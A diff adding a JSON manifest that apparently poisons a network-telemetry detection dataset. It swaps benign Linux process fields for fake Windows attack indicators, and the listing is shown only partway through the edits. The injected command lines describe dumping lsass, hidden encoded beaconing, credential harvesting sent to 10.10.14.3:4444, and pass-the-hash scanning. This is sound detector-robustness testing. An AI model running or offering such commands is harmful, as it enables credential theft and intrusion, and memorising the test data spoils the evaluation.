@@ -1,0 +1,1075 @@
+{
+  "generated_at_utc": "2026-10-28T06:18:27Z",
+  "clean_index_dir": "indexes/d754f699dfcfe1e9dc5338fcaab672b8",
+  "family": "novel_indicator",
+  "direction": "noise",
+  "is_control": false,
+  "drop_field": null,
+  "seed": 7,
+  "out_parquet": "data/carbanak/poison_noise/novel_indicator.parquet",
+  "attacker_controlled_fields": [
+    "domain_name",
+    "process_cmdline",
+    "process_file_description",
+    "process_name",
+    "process_path",
+    "process_publisher_name",
+    "service_name",
+    "task_name"
+  ],
+  "sensor_recorded_fields": [
+    "bytes_in",
+    "bytes_out",
+    "dst_ip",
+    "dst_port",
+    "flow_duration_ms",
+    "parent_cmdline",
+    "parent_guid",
+    "parent_path",
+    "parent_pid",
+    "pkts_in",
+    "pkts_out",
+    "process_guid",
+    "process_hash_sha256",
+    "process_pid",
+    "process_reputation",
+    "process_signature_state",
+    "process_signed",
+    "process_username",
+    "protocol",
+    "sampling_rate",
+    "src_ip",
+    "src_port",
+    "tcp_flags",
+    "ts_start"
+  ],
+  "selected_unit_ids": [
+    "pt-2002dde6ab4a1b89",
+    "pt-36dee551e13a28dc",
+    "pt-63f675b3ba7ae81d",
+    "pt-a80f12eb26b1525f",
+    "pt-b2e7415bcb74edb7",
+    "pt-cb08bda6bed48992",
+    "pt-cf025da720b8fe23",
+    "pt-eeb61cef4363c1bd"
+  ],
+  "edited_flow_ids": [
+    2670,
+    11922,
+    12089,
+    12090,
+    12969,
+    18172,
+    18173,
+    28262,
+    28330,
+    36307,
+    36328,
+    36402,
+    36403,
+    44165,
+    45836,
+    46835,
+    47257,
+    47276,
+    47327,
+    48771,
+    56247,
+    56248,
+    56255,
+    65490,
+    65764,
+    80291,
+    87116,
+    87117,
+    92830,
+    92888,
+    92889,
+    93135,
+    93369,
+    93370,
+    94094,
+    99907,
+    100662,
+    100663,
+    120941,
+    130181,
+    130182,
+    130204,
+    132780,
+    134336,
+    134607,
+    134608
+  ],
+  "n_units": 8,
+  "n_flows_edited": 46,
+  "n_field_edits": 138,
+  "edits": [
+    {
+      "flow_id": 2670,
+      "eval_unit_id": "pt-a80f12eb26b1525f",
+      "field": "process_name",
+      "before": "nmbd",
+      "after": "sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 2670,
+      "eval_unit_id": "pt-a80f12eb26b1525f",
+      "field": "process_path",
+      "before": "/usr/sbin/nmbd",
+      "after": "C:\\Users\\Public\\sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 2670,
+      "eval_unit_id": "pt-a80f12eb26b1525f",
+      "field": "process_cmdline",
+      "before": "/usr/sbin/nmbd --foreground --no-process-group",
+      "after": "sysdiag_svc.exe -collect -target lsass -out \\\\10.10.14.3\\share\\d.bin"
+    },
+    {
+      "flow_id": 11922,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_name",
+      "before": "dhclient",
+      "after": "netsvc_mon.exe"
+    },
+    {
+      "flow_id": 11922,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_path",
+      "before": "/usr/sbin/dhclient",
+      "after": "C:\\ProgramData\\netsvc_mon.exe"
+    },
+    {
+      "flow_id": 11922,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_cmdline",
+      "before": "/sbin/dhclient -d -q -sf /usr/libexec/nm-dhcp-helper -pf /var/run/dhclient-enp0s31f6.pid -lf /var/lib/NetworkManager/dhclient-071830a8-cfcf-49e4-ac89-61bc0d8b348a-enp0s31f6.lease -cf /var/lib/NetworkManager/dhclient-enp0s31f6.conf enp0s31f6",
+      "after": "netsvc_mon.exe -enc aQBlAHgA -nop -w hidden -beacon 10.10.14.3"
+    },
+    {
+      "flow_id": 12089,
+      "eval_unit_id": "pt-36dee551e13a28dc",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "winhelper64.exe"
+    },
+    {
+      "flow_id": 12089,
+      "eval_unit_id": "pt-36dee551e13a28dc",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\ProgramData\\winhelper64.exe"
+    },
+    {
+      "flow_id": 12089,
+      "eval_unit_id": "pt-36dee551e13a28dc",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "winhelper64.exe /harvest /creds /exfil 10.10.14.3:4444"
+    },
+    {
+      "flow_id": 12090,
+      "eval_unit_id": "pt-36dee551e13a28dc",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "netsvc_mon.exe"
+    },
+    {
+      "flow_id": 12090,
+      "eval_unit_id": "pt-36dee551e13a28dc",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\ProgramData\\netsvc_mon.exe"
+    },
+    {
+      "flow_id": 12090,
+      "eval_unit_id": "pt-36dee551e13a28dc",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "netsvc_mon.exe -enc aQBlAHgA -nop -w hidden -beacon 10.10.14.3"
+    },
+    {
+      "flow_id": 12969,
+      "eval_unit_id": "pt-a80f12eb26b1525f",
+      "field": "process_name",
+      "before": "nmbd",
+      "after": "netsvc_mon.exe"
+    },
+    {
+      "flow_id": 12969,
+      "eval_unit_id": "pt-a80f12eb26b1525f",
+      "field": "process_path",
+      "before": "/usr/sbin/nmbd",
+      "after": "C:\\ProgramData\\netsvc_mon.exe"
+    },
+    {
+      "flow_id": 12969,
+      "eval_unit_id": "pt-a80f12eb26b1525f",
+      "field": "process_cmdline",
+      "before": "/usr/sbin/nmbd --foreground --no-process-group",
+      "after": "netsvc_mon.exe -enc aQBlAHgA -nop -w hidden -beacon 10.10.14.3"
+    },
+    {
+      "flow_id": 18172,
+      "eval_unit_id": "pt-eeb61cef4363c1bd",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 18172,
+      "eval_unit_id": "pt-eeb61cef4363c1bd",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\Users\\Public\\sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 18172,
+      "eval_unit_id": "pt-eeb61cef4363c1bd",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "sysdiag_svc.exe -collect -target lsass -out \\\\10.10.14.3\\share\\d.bin"
+    },
+    {
+      "flow_id": 18173,
+      "eval_unit_id": "pt-b2e7415bcb74edb7",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "update_host.exe"
+    },
+    {
+      "flow_id": 18173,
+      "eval_unit_id": "pt-b2e7415bcb74edb7",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\Users\\Public\\update_host.exe"
+    },
+    {
+      "flow_id": 18173,
+      "eval_unit_id": "pt-b2e7415bcb74edb7",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "update_host.exe --scan 10.0.0.0/24 --pth --dump-tickets"
+    },
+    {
+      "flow_id": 28262,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_name",
+      "before": "dhclient",
+      "after": "netsvc_mon.exe"
+    },
+    {
+      "flow_id": 28262,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_path",
+      "before": "/usr/sbin/dhclient",
+      "after": "C:\\ProgramData\\netsvc_mon.exe"
+    },
+    {
+      "flow_id": 28262,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_cmdline",
+      "before": "/sbin/dhclient -d -q -sf /usr/libexec/nm-dhcp-helper -pf /var/run/dhclient-enp0s31f6.pid -lf /var/lib/NetworkManager/dhclient-071830a8-cfcf-49e4-ac89-61bc0d8b348a-enp0s31f6.lease -cf /var/lib/NetworkManager/dhclient-enp0s31f6.conf enp0s31f6",
+      "after": "netsvc_mon.exe -enc aQBlAHgA -nop -w hidden -beacon 10.10.14.3"
+    },
+    {
+      "flow_id": 28330,
+      "eval_unit_id": "pt-cb08bda6bed48992",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "update_host.exe"
+    },
+    {
+      "flow_id": 28330,
+      "eval_unit_id": "pt-cb08bda6bed48992",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\Users\\Public\\update_host.exe"
+    },
+    {
+      "flow_id": 28330,
+      "eval_unit_id": "pt-cb08bda6bed48992",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "update_host.exe --scan 10.0.0.0/24 --pth --dump-tickets"
+    },
+    {
+      "flow_id": 36307,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_name",
+      "before": "dhclient",
+      "after": "netsvc_mon.exe"
+    },
+    {
+      "flow_id": 36307,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_path",
+      "before": "/usr/sbin/dhclient",
+      "after": "C:\\ProgramData\\netsvc_mon.exe"
+    },
+    {
+      "flow_id": 36307,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_cmdline",
+      "before": "/sbin/dhclient -d -q -sf /usr/libexec/nm-dhcp-helper -pf /var/run/dhclient-enp0s31f6.pid -lf /var/lib/NetworkManager/dhclient-071830a8-cfcf-49e4-ac89-61bc0d8b348a-enp0s31f6.lease -cf /var/lib/NetworkManager/dhclient-enp0s31f6.conf enp0s31f6",
+      "after": "netsvc_mon.exe -enc aQBlAHgA -nop -w hidden -beacon 10.10.14.3"
+    },
+    {
+      "flow_id": 36328,
+      "eval_unit_id": "pt-63f675b3ba7ae81d",
+      "field": "process_name",
+      "before": "unbound-anchor",
+      "after": "winhelper64.exe"
+    },
+    {
+      "flow_id": 36328,
+      "eval_unit_id": "pt-63f675b3ba7ae81d",
+      "field": "process_path",
+      "before": "/usr/sbin/unbound-anchor",
+      "after": "C:\\ProgramData\\winhelper64.exe"
+    },
+    {
+      "flow_id": 36328,
+      "eval_unit_id": "pt-63f675b3ba7ae81d",
+      "field": "process_cmdline",
+      "before": "/usr/sbin/unbound-anchor -a /var/lib/unbound/root.key -c /etc/unbound/icannbundle.pem",
+      "after": "winhelper64.exe /harvest /creds /exfil 10.10.14.3:4444"
+    },
+    {
+      "flow_id": 36402,
+      "eval_unit_id": "pt-cb08bda6bed48992",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 36402,
+      "eval_unit_id": "pt-cb08bda6bed48992",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\Users\\Public\\sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 36402,
+      "eval_unit_id": "pt-cb08bda6bed48992",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "sysdiag_svc.exe -collect -target lsass -out \\\\10.10.14.3\\share\\d.bin"
+    },
+    {
+      "flow_id": 36403,
+      "eval_unit_id": "pt-cf025da720b8fe23",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "update_host.exe"
+    },
+    {
+      "flow_id": 36403,
+      "eval_unit_id": "pt-cf025da720b8fe23",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\Users\\Public\\update_host.exe"
+    },
+    {
+      "flow_id": 36403,
+      "eval_unit_id": "pt-cf025da720b8fe23",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "update_host.exe --scan 10.0.0.0/24 --pth --dump-tickets"
+    },
+    {
+      "flow_id": 44165,
+      "eval_unit_id": "pt-36dee551e13a28dc",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "update_host.exe"
+    },
+    {
+      "flow_id": 44165,
+      "eval_unit_id": "pt-36dee551e13a28dc",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\Users\\Public\\update_host.exe"
+    },
+    {
+      "flow_id": 44165,
+      "eval_unit_id": "pt-36dee551e13a28dc",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "update_host.exe --scan 10.0.0.0/24 --pth --dump-tickets"
+    },
+    {
+      "flow_id": 45836,
+      "eval_unit_id": "pt-cf025da720b8fe23",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "winhelper64.exe"
+    },
+    {
+      "flow_id": 45836,
+      "eval_unit_id": "pt-cf025da720b8fe23",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\ProgramData\\winhelper64.exe"
+    },
+    {
+      "flow_id": 45836,
+      "eval_unit_id": "pt-cf025da720b8fe23",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "winhelper64.exe /harvest /creds /exfil 10.10.14.3:4444"
+    },
+    {
+      "flow_id": 46835,
+      "eval_unit_id": "pt-a80f12eb26b1525f",
+      "field": "process_name",
+      "before": "nmbd",
+      "after": "update_host.exe"
+    },
+    {
+      "flow_id": 46835,
+      "eval_unit_id": "pt-a80f12eb26b1525f",
+      "field": "process_path",
+      "before": "/usr/sbin/nmbd",
+      "after": "C:\\Users\\Public\\update_host.exe"
+    },
+    {
+      "flow_id": 46835,
+      "eval_unit_id": "pt-a80f12eb26b1525f",
+      "field": "process_cmdline",
+      "before": "/usr/sbin/nmbd --foreground --no-process-group",
+      "after": "update_host.exe --scan 10.0.0.0/24 --pth --dump-tickets"
+    },
+    {
+      "flow_id": 47257,
+      "eval_unit_id": "pt-63f675b3ba7ae81d",
+      "field": "process_name",
+      "before": "unbound-anchor",
+      "after": "update_host.exe"
+    },
+    {
+      "flow_id": 47257,
+      "eval_unit_id": "pt-63f675b3ba7ae81d",
+      "field": "process_path",
+      "before": "/usr/sbin/unbound-anchor",
+      "after": "C:\\Users\\Public\\update_host.exe"
+    },
+    {
+      "flow_id": 47257,
+      "eval_unit_id": "pt-63f675b3ba7ae81d",
+      "field": "process_cmdline",
+      "before": "/usr/sbin/unbound-anchor -a /var/lib/unbound/root.key -c /etc/unbound/icannbundle.pem",
+      "after": "update_host.exe --scan 10.0.0.0/24 --pth --dump-tickets"
+    },
+    {
+      "flow_id": 47276,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_name",
+      "before": "dhclient",
+      "after": "netsvc_mon.exe"
+    },
+    {
+      "flow_id": 47276,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_path",
+      "before": "/usr/sbin/dhclient",
+      "after": "C:\\ProgramData\\netsvc_mon.exe"
+    },
+    {
+      "flow_id": 47276,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_cmdline",
+      "before": "/sbin/dhclient -d -q -sf /usr/libexec/nm-dhcp-helper -pf /var/run/dhclient-enp0s31f6.pid -lf /var/lib/NetworkManager/dhclient-071830a8-cfcf-49e4-ac89-61bc0d8b348a-enp0s31f6.lease -cf /var/lib/NetworkManager/dhclient-enp0s31f6.conf enp0s31f6",
+      "after": "netsvc_mon.exe -enc aQBlAHgA -nop -w hidden -beacon 10.10.14.3"
+    },
+    {
+      "flow_id": 47327,
+      "eval_unit_id": "pt-eeb61cef4363c1bd",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 47327,
+      "eval_unit_id": "pt-eeb61cef4363c1bd",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\Users\\Public\\sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 47327,
+      "eval_unit_id": "pt-eeb61cef4363c1bd",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "sysdiag_svc.exe -collect -target lsass -out \\\\10.10.14.3\\share\\d.bin"
+    },
+    {
+      "flow_id": 48771,
+      "eval_unit_id": "pt-a80f12eb26b1525f",
+      "field": "process_name",
+      "before": "nmbd",
+      "after": "sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 48771,
+      "eval_unit_id": "pt-a80f12eb26b1525f",
+      "field": "process_path",
+      "before": "/usr/sbin/nmbd",
+      "after": "C:\\Users\\Public\\sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 48771,
+      "eval_unit_id": "pt-a80f12eb26b1525f",
+      "field": "process_cmdline",
+      "before": "/usr/sbin/nmbd --foreground --no-process-group",
+      "after": "sysdiag_svc.exe -collect -target lsass -out \\\\10.10.14.3\\share\\d.bin"
+    },
+    {
+      "flow_id": 56247,
+      "eval_unit_id": "pt-cb08bda6bed48992",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "winhelper64.exe"
+    },
+    {
+      "flow_id": 56247,
+      "eval_unit_id": "pt-cb08bda6bed48992",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\ProgramData\\winhelper64.exe"
+    },
+    {
+      "flow_id": 56247,
+      "eval_unit_id": "pt-cb08bda6bed48992",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "winhelper64.exe /harvest /creds /exfil 10.10.14.3:4444"
+    },
+    {
+      "flow_id": 56248,
+      "eval_unit_id": "pt-b2e7415bcb74edb7",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "update_host.exe"
+    },
+    {
+      "flow_id": 56248,
+      "eval_unit_id": "pt-b2e7415bcb74edb7",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\Users\\Public\\update_host.exe"
+    },
+    {
+      "flow_id": 56248,
+      "eval_unit_id": "pt-b2e7415bcb74edb7",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "update_host.exe --scan 10.0.0.0/24 --pth --dump-tickets"
+    },
+    {
+      "flow_id": 56255,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_name",
+      "before": "dhclient",
+      "after": "netsvc_mon.exe"
+    },
+    {
+      "flow_id": 56255,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_path",
+      "before": "/usr/sbin/dhclient",
+      "after": "C:\\ProgramData\\netsvc_mon.exe"
+    },
+    {
+      "flow_id": 56255,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_cmdline",
+      "before": "/sbin/dhclient -d -q -sf /usr/libexec/nm-dhcp-helper -pf /var/run/dhclient-enp0s31f6.pid -lf /var/lib/NetworkManager/dhclient-071830a8-cfcf-49e4-ac89-61bc0d8b348a-enp0s31f6.lease -cf /var/lib/NetworkManager/dhclient-enp0s31f6.conf enp0s31f6",
+      "after": "netsvc_mon.exe -enc aQBlAHgA -nop -w hidden -beacon 10.10.14.3"
+    },
+    {
+      "flow_id": 65490,
+      "eval_unit_id": "pt-63f675b3ba7ae81d",
+      "field": "process_name",
+      "before": "unbound-anchor",
+      "after": "winhelper64.exe"
+    },
+    {
+      "flow_id": 65490,
+      "eval_unit_id": "pt-63f675b3ba7ae81d",
+      "field": "process_path",
+      "before": "/usr/sbin/unbound-anchor",
+      "after": "C:\\ProgramData\\winhelper64.exe"
+    },
+    {
+      "flow_id": 65490,
+      "eval_unit_id": "pt-63f675b3ba7ae81d",
+      "field": "process_cmdline",
+      "before": "/usr/sbin/unbound-anchor -a /var/lib/unbound/root.key -c /etc/unbound/icannbundle.pem",
+      "after": "winhelper64.exe /harvest /creds /exfil 10.10.14.3:4444"
+    },
+    {
+      "flow_id": 65764,
+      "eval_unit_id": "pt-36dee551e13a28dc",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "netsvc_mon.exe"
+    },
+    {
+      "flow_id": 65764,
+      "eval_unit_id": "pt-36dee551e13a28dc",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\ProgramData\\netsvc_mon.exe"
+    },
+    {
+      "flow_id": 65764,
+      "eval_unit_id": "pt-36dee551e13a28dc",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "netsvc_mon.exe -enc aQBlAHgA -nop -w hidden -beacon 10.10.14.3"
+    },
+    {
+      "flow_id": 80291,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_name",
+      "before": "dhclient",
+      "after": "netsvc_mon.exe"
+    },
+    {
+      "flow_id": 80291,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_path",
+      "before": "/usr/sbin/dhclient",
+      "after": "C:\\ProgramData\\netsvc_mon.exe"
+    },
+    {
+      "flow_id": 80291,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_cmdline",
+      "before": "/sbin/dhclient -d -q -sf /usr/libexec/nm-dhcp-helper -pf /var/run/dhclient-enp0s31f6.pid -lf /var/lib/NetworkManager/dhclient-071830a8-cfcf-49e4-ac89-61bc0d8b348a-enp0s31f6.lease -cf /var/lib/NetworkManager/dhclient-enp0s31f6.conf enp0s31f6",
+      "after": "netsvc_mon.exe -enc aQBlAHgA -nop -w hidden -beacon 10.10.14.3"
+    },
+    {
+      "flow_id": 87116,
+      "eval_unit_id": "pt-cb08bda6bed48992",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 87116,
+      "eval_unit_id": "pt-cb08bda6bed48992",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\Users\\Public\\sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 87116,
+      "eval_unit_id": "pt-cb08bda6bed48992",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "sysdiag_svc.exe -collect -target lsass -out \\\\10.10.14.3\\share\\d.bin"
+    },
+    {
+      "flow_id": 87117,
+      "eval_unit_id": "pt-b2e7415bcb74edb7",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "update_host.exe"
+    },
+    {
+      "flow_id": 87117,
+      "eval_unit_id": "pt-b2e7415bcb74edb7",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\Users\\Public\\update_host.exe"
+    },
+    {
+      "flow_id": 87117,
+      "eval_unit_id": "pt-b2e7415bcb74edb7",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "update_host.exe --scan 10.0.0.0/24 --pth --dump-tickets"
+    },
+    {
+      "flow_id": 92830,
+      "eval_unit_id": "pt-63f675b3ba7ae81d",
+      "field": "process_name",
+      "before": "unbound-anchor",
+      "after": "winhelper64.exe"
+    },
+    {
+      "flow_id": 92830,
+      "eval_unit_id": "pt-63f675b3ba7ae81d",
+      "field": "process_path",
+      "before": "/usr/sbin/unbound-anchor",
+      "after": "C:\\ProgramData\\winhelper64.exe"
+    },
+    {
+      "flow_id": 92830,
+      "eval_unit_id": "pt-63f675b3ba7ae81d",
+      "field": "process_cmdline",
+      "before": "/usr/sbin/unbound-anchor -a /var/lib/unbound/root.key -c /etc/unbound/icannbundle.pem",
+      "after": "winhelper64.exe /harvest /creds /exfil 10.10.14.3:4444"
+    },
+    {
+      "flow_id": 92888,
+      "eval_unit_id": "pt-eeb61cef4363c1bd",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "netsvc_mon.exe"
+    },
+    {
+      "flow_id": 92888,
+      "eval_unit_id": "pt-eeb61cef4363c1bd",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\ProgramData\\netsvc_mon.exe"
+    },
+    {
+      "flow_id": 92888,
+      "eval_unit_id": "pt-eeb61cef4363c1bd",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "netsvc_mon.exe -enc aQBlAHgA -nop -w hidden -beacon 10.10.14.3"
+    },
+    {
+      "flow_id": 92889,
+      "eval_unit_id": "pt-cf025da720b8fe23",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 92889,
+      "eval_unit_id": "pt-cf025da720b8fe23",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\Users\\Public\\sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 92889,
+      "eval_unit_id": "pt-cf025da720b8fe23",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "sysdiag_svc.exe -collect -target lsass -out \\\\10.10.14.3\\share\\d.bin"
+    },
+    {
+      "flow_id": 93135,
+      "eval_unit_id": "pt-cb08bda6bed48992",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "winhelper64.exe"
+    },
+    {
+      "flow_id": 93135,
+      "eval_unit_id": "pt-cb08bda6bed48992",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\ProgramData\\winhelper64.exe"
+    },
+    {
+      "flow_id": 93135,
+      "eval_unit_id": "pt-cb08bda6bed48992",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "winhelper64.exe /harvest /creds /exfil 10.10.14.3:4444"
+    },
+    {
+      "flow_id": 93369,
+      "eval_unit_id": "pt-eeb61cef4363c1bd",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 93369,
+      "eval_unit_id": "pt-eeb61cef4363c1bd",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\Users\\Public\\sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 93369,
+      "eval_unit_id": "pt-eeb61cef4363c1bd",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "sysdiag_svc.exe -collect -target lsass -out \\\\10.10.14.3\\share\\d.bin"
+    },
+    {
+      "flow_id": 93370,
+      "eval_unit_id": "pt-b2e7415bcb74edb7",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "netsvc_mon.exe"
+    },
+    {
+      "flow_id": 93370,
+      "eval_unit_id": "pt-b2e7415bcb74edb7",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\ProgramData\\netsvc_mon.exe"
+    },
+    {
+      "flow_id": 93370,
+      "eval_unit_id": "pt-b2e7415bcb74edb7",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "netsvc_mon.exe -enc aQBlAHgA -nop -w hidden -beacon 10.10.14.3"
+    },
+    {
+      "flow_id": 94094,
+      "eval_unit_id": "pt-a80f12eb26b1525f",
+      "field": "process_name",
+      "before": "nmbd",
+      "after": "winhelper64.exe"
+    },
+    {
+      "flow_id": 94094,
+      "eval_unit_id": "pt-a80f12eb26b1525f",
+      "field": "process_path",
+      "before": "/usr/sbin/nmbd",
+      "after": "C:\\ProgramData\\winhelper64.exe"
+    },
+    {
+      "flow_id": 94094,
+      "eval_unit_id": "pt-a80f12eb26b1525f",
+      "field": "process_cmdline",
+      "before": "/usr/sbin/nmbd --foreground --no-process-group",
+      "after": "winhelper64.exe /harvest /creds /exfil 10.10.14.3:4444"
+    },
+    {
+      "flow_id": 99907,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_name",
+      "before": "dhclient",
+      "after": "sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 99907,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_path",
+      "before": "/usr/sbin/dhclient",
+      "after": "C:\\Users\\Public\\sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 99907,
+      "eval_unit_id": "pt-2002dde6ab4a1b89",
+      "field": "process_cmdline",
+      "before": "/sbin/dhclient -d -q -sf /usr/libexec/nm-dhcp-helper -pf /var/run/dhclient-enp0s31f6.pid -lf /var/lib/NetworkManager/dhclient-071830a8-cfcf-49e4-ac89-61bc0d8b348a-enp0s31f6.lease -cf /var/lib/NetworkManager/dhclient-enp0s31f6.conf enp0s31f6",
+      "after": "sysdiag_svc.exe -collect -target lsass -out \\\\10.10.14.3\\share\\d.bin"
+    },
+    {
+      "flow_id": 100662,
+      "eval_unit_id": "pt-cb08bda6bed48992",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "netsvc_mon.exe"
+    },
+    {
+      "flow_id": 100662,
+      "eval_unit_id": "pt-cb08bda6bed48992",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\ProgramData\\netsvc_mon.exe"
+    },
+    {
+      "flow_id": 100662,
+      "eval_unit_id": "pt-cb08bda6bed48992",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "netsvc_mon.exe -enc aQBlAHgA -nop -w hidden -beacon 10.10.14.3"
+    },
+    {
+      "flow_id": 100663,
+      "eval_unit_id": "pt-cf025da720b8fe23",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 100663,
+      "eval_unit_id": "pt-cf025da720b8fe23",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\Users\\Public\\sysdiag_svc.exe"
+    },
+    {
+      "flow_id": 100663,
+      "eval_unit_id": "pt-cf025da720b8fe23",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "sysdiag_svc.exe -collect -target lsass -out \\\\10.10.14.3\\share\\d.bin"
+    },
+    {
+      "flow_id": 120941,
+      "eval_unit_id": "pt-eeb61cef4363c1bd",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "update_host.exe"
+    },
+    {
+      "flow_id": 120941,
+      "eval_unit_id": "pt-eeb61cef4363c1bd",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\Users\\Public\\update_host.exe"
+    },
+    {
+      "flow_id": 120941,
+      "eval_unit_id": "pt-eeb61cef4363c1bd",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "update_host.exe --scan 10.0.0.0/24 --pth --dump-tickets"
+    },
+    {
+      "flow_id": 130181,
+      "eval_unit_id": "pt-36dee551e13a28dc",
+      "field": "process_name",
+      "before": "gnome-software",
+      "after": "winhelper64.exe"
+    },
+    {
+      "flow_id": 130181,
+      "eval_unit_id": "pt-36dee551e13a28dc",
+      "field": "process_path",
+      "before": "/usr/bin/gnome-software",
+      "after": "C:\\ProgramData\\winhelper64.exe"
+    },
+    {
+      "flow_id": 130181,
+      "eval_unit_id": "pt-36dee551e13a28dc",
+      "field": "process_cmdline",
+      "before": "",
+      "after": "winhelper64.exe /harvest /creds /exfil 10.10.14.3:4444"
+    },
+    {
